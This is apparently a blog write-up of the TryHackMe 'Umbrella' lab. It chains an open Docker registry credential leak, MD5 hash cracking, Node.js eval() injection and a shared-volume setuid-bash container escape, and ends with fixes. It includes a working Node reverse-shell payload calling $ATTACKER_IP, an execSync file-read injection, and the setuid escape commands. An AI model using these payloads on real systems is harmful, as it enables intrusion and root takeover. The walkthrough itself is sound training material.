@@ -1,0 +1,213 @@
+---
+title: 'Umbrella'
+description: 'An open Docker registry leaks DB credentials; MySQL MD5 hashes crack to an SSH login, a Node.js eval() gives RCE as root in a container, and a host-mounted volume plus a setuid bash escape to root on the host.'
+date: 2026-07-30
+platform: tryhackme
+room: 'Umbrella'
+roomUrl: 'https://tryhackme.com/room/umbrella'
+difficulty: medium
+tags:
+  - 'docker'
+  - 'mysql'
+  - 'md5'
+  - 'password-cracking'
+  - 'ssh'
+  - 'rce'
+  - 'container-escape'
+  - 'privesc'
+  - 'linux'
+  - 'javascript'
+vulnClasses:
+  - 'cleartext database credentials'
+  - 'weak cryptographic hash'
+  - 'password reuse'
+  - 'insecure command execution'
+translation: done
+draft: false
+---
+
+## **TryHackMe: Umbrella — An Open Docker Registry, a Node eval() RCE, and a Shared-Volume Container Escape**
+
+_A walkthrough of the "Umbrella" boot2root on TryHackMe. An exposed Docker registry hands over the app image's build metadata, which leaks the database root password. MySQL yields MD5 password hashes that crack to an SSH login; the Node.js time-tracking app passes user input straight to_ _`eval()`_ _for RCE as root inside a container; and a host directory mounted into that container lets us drop a setuid_ _`bash`_ _that gives root on the host._
+
+> Flags, cracked/leaked passwords, and the attacker IP are redacted. Umbrella is an authorized training room on TryHackMe; everything here was performed against a legal practice target. Flag values are shown as `THM{<redacted>}`; the plaintext half of any credential is withheld.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+**Open Docker registry** on 5000 → `/v2/_catalog` → pull the `umbrella/timetracking` **manifest**, whose build env leaks `DB_USER=root` / `DB_PASS=<redacted>` → connect to **MySQL** (3306), dump the `users` table of **MD5 hashes**, crack them → one reused password logs in over **SSH** as `claire-r` (**user.txt**) → the container app's `/time` route runs `eval(request.body.time)` → **Node RCE** gives a shell as **root inside the container** → the host dir `~/timeTracker-src/logs` is **mounted into the container** → as container-root, `cp /bin/bash` into the shared `/logs` and `chmod +s` it → on the host, `claire-r` runs `./bash -p` → **root** (**root.txt**).
+
+</Callout>
+
+### **The target**
+
+```text
+export IP=<target-ip>
+export ATTACKER_IP=<your-tun0-ip>
+```
+
+```text
+PORT     STATE SERVICE VERSION
+22/tcp   open  ssh     OpenSSH 8.2p1 Ubuntu
+3306/tcp open  mysql   MySQL 5.7.40
+5000/tcp open  http    Docker Registry (API: 2.0)
+8080/tcp open  http    Node.js (Express middleware)   # http-title: Login
+```
+
+### **Step 1 — Loot the open Docker registry**
+
+An exposed registry answers unauthenticated API calls. List repositories, tags, and then pull the image manifest:
+
+```text
+curl http://$IP:5000/v2/_catalog
+# {"repositories":["umbrella/timetracking"]}
+
+curl http://$IP:5000/v2/umbrella/timetracking/tags/list
+# {"name":"umbrella/timetracking","tags":["latest"]}
+
+curl http://$IP:5000/v2/umbrella/timetracking/manifests/latest
+```
+
+The manifest's `v1Compatibility` history embeds the container's build-time environment variables — including the database root password:
+
+```text
+"Env":[ ... "DB_USER=root","DB_PASS=<redacted>","DB_DATABASE=timetracking", ... ]
+```
+
+<Callout type="insight">
+
+A Docker image is not a secret store. Every `ENV` baked into a layer is readable by anyone who can reach the registry (or `docker pull`/`history` the image). Secrets belong in runtime config or a vault, never in the image.
+
+</Callout>
+
+### **Step 2 — MySQL: dump and crack the hashes**
+
+The leaked root credential logs straight into MySQL:
+
+```text
+mysql -h $IP -u root -p'<redacted>' --ssl=0
+MySQL> use timetracking;
+MySQL> select user,pass from users;
+# claire-r | 2ac9cb7dc02b3c0083eb70898e549b63 | ...
+# chris-r  | 0d107d09f5bbe40cade3de5c71e9e9b7 | ...
+# jill-v   | d5c0607301ad5d5c1528962a83992ac8 | ...
+# barry-b  | 4a04890400b5d7bac101baace5d7e994 | ...
+```
+
+`hash-identifier` calls them MD5; they crack instantly against `rockyou`:
+
+```text
+claire-r:<redacted>
+chris-r:<redacted>
+jill-v:<redacted>
+barry-b:<redacted>
+```
+
+### **Step 3 — SSH as claire-r (user flag)**
+
+One of the cracked passwords is reused for SSH:
+
+```text
+ssh claire-r@$IP
+claire-r@umbrella:~$ cat user.txt
+# THM{<redacted>}
+```
+
+`claire-r`'s home contains `timeTracker-src/` — the source of the Node app on 8080, plus its `docker-compose.yml`.
+
+### **Step 4 — Node.js eval() RCE inside the container**
+
+`app.js` runs the `/time` POST body through `eval()`:
+
+```text
+app.post('/time', function(request, response) {
+    let timeCalc = parseInt(eval(request.body.time));   // user input -> eval()
+    ...
+});
+```
+
+User-controlled input into `eval()` is direct code execution. A quick proof reads a file:
+
+```text
+time=arguments[1].end(require('child_process').execSync('cat /etc/passwd'))
+```
+
+Then a Node reverse-shell payload drops a shell — running as **root inside the container**:
+
+```text
+time=(function(){var net=require('net'),cp=require('child_process'),sh=cp.spawn('sh',[]);var c=new net.Socket();c.connect(4445,'$ATTACKER_IP',function(){c.pipe(sh.stdin);sh.stdout.pipe(c);sh.stderr.pipe(c);});return /a/;})();
+```
+
+```text
+nc -lvnp 4445
+# connect from 10.x.x.x -> root (in container)
+```
+
+### **Step 5 — Shared-volume container escape to host root**
+
+`docker-compose.yml` mounts a host directory into the container:
+
+```text
+app:
+  volumes:
+    - ./logs:/logs      # host ~/timeTracker-src/logs  <->  container /logs
+```
+
+That `/logs` is the same inode on both sides. As **root inside the container**, we copy `bash` there and set the setuid bit; the file is then owned by root with setuid on the **host** too:
+
+```text
+# inside the container (root):
+cp /bin/bash /logs/bash
+chmod +s /logs/bash
+```
+
+<Callout type="insight">
+
+The container runs as root and shares a writable volume with the host. A setuid-root binary written from the container keeps its root ownership and setuid bit on the host filesystem — so a low-priv host user can execute it with `-p` and keep root's effective UID. Root-in-container + a shared writable mount = root on the host.
+
+</Callout>
+
+Back in the host SSH session as `claire-r`, run it with `-p` to preserve privileges:
+
+```text
+claire-r@umbrella:~/timeTracker-src/logs$ ./bash -p
+bash-5.1# id -> uid=1001(claire-r) euid=0(root)
+bash-5.1# cat /root/root.txt
+# THM{<redacted>}
+```
+
+### **Impact**
+
+<Callout type="critical">
+
+**Critical — full host compromise (CVSS 3.1 \~9.8,** **`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`\*\***).\*\* The chain is remote and ends at host root:
+
+- An **unauthenticated Docker registry** discloses **database credentials** baked into the image.
+- Those credentials + **weak (MD5) password storage** yield cracked logins, and **password reuse** turns one into SSH access.
+- `eval()` on user input is **remote code execution** as root inside the container.
+- A **writable host-mounted volume** plus a **root container** escalates container-root to **host root**.
+
+</Callout>
+
+### **Recommended fix**
+
+<Callout type="fix">
+
+1. **Don't expose the registry, and keep secrets out of images.** Require auth on the registry; pass secrets at runtime (Docker secrets / env injected at deploy), never baked into layers. Rotate the leaked `DB_PASS`.
+2. **Never** **`eval()`** **user input.** Parse the duration with a real parser; if math is needed, use a safe evaluator with no access to `require`.
+3. **Hash passwords with bcrypt/argon2** and forbid reuse across app and SSH.
+4. **Harden the container.** Run as a non-root user, drop capabilities, and avoid mounting writable host directories; if a mount is required, make it read-only and never let the container run as root.
+
+</Callout>
+
+### **Takeaways**
+
+- **Open registries are credential dumps.** `/v2/_catalog` → manifest is a reliable path to baked-in secrets.
+- **`eval()`** **is RCE.** Any user input reaching it is game over for the process.
+- **Root-in-container is not isolation.** With a shared writable mount, container-root trivially becomes host-root via a setuid binary.
+- **Least privilege at every layer** — registry auth, hashed passwords, non-root containers, read-only mounts — each would have broken this chain.
+
+Thanks for reading. Umbrella is a compact lesson in container hygiene: a leaky image, an `eval()`, and a careless volume mount turn an exposed registry into root on the host.
